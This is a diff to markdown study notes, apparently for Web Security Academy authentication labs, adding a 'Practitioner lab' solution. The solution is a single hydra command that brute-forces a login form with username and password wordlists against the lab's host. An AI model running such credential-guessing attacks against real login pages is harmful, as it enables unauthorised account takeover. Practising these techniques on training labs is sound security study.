@@ -42,6 +42,24 @@
 
 </details>
 
+<details>
+<summary>
+
+### Practitioner lab: 
+
+</summary>
+
+******
+
+- Solution
+
+    1.
+    ```
+    hydra -L usernames.txt -P passwords.txt uuid.web-security-academy.net https-post-form "/login:username=^USER^&password=^PASS^:Invalid username or password."
+    ```
+
+</details>
+
 ## multi-factor
 
 <details>
